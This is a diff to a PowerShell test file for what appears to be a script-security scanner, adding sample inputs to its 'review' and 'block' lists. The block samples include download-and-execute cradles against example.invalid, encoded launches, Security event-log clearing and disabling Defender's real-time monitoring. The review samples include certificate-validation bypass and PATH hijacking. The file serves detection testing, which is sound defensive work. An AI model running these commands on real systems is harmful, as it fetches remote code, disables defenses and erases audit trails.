@@ -35,7 +35,13 @@ $review = @(
     '[System.IO.StreamWriter]"C:\evil.txt"',
     '[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}',
     '(Get-Item /tmp/x).AppendText()',
-    'Get-PfxCertificate C:\cert.pfx'
+    'Get-PfxCertificate C:\cert.pfx',
+    'param([System.IO.StreamWriter]$sw = "C:\evil.txt")',
+    'class X : System.IO.FileSystemWatcher {}',
+    'class X { [System.IO.StreamWriter]$w = "C:\evil.txt" }',
+    '$env:PATH = "C:\evil"',
+    '[string]$env:PSModulePath = "\\evil\share"',
+    '[System.IO.Path]::GetTempFileName()'
 )
 $block = @(
     'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
@@ -54,7 +60,11 @@ $block = @(
     '[System.AppDomain]::CurrentDomain.Load($bytes)',
     'powershell "-enc" SQBFAFgA',
     "powershell '-e' SQBFAFgA",
-    'wevtutil clear-log Security'
+    'wevtutil clear-log Security',
+    "wevtutil 'cl' Security",
+    'Add-Type -MemberDefinition "[DllImport(\"ntdll.dll\")] public static extern int NtAllocateVirtualMemory();"',
+    'class Evil { static [void] Go() { Set-MpPreference -DisableRealtimeMonitoring $true } }',
+    'class Evil { static [void] Go() { powershell -enc SQBFAFgA } }'
 )
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
 $failed = 0
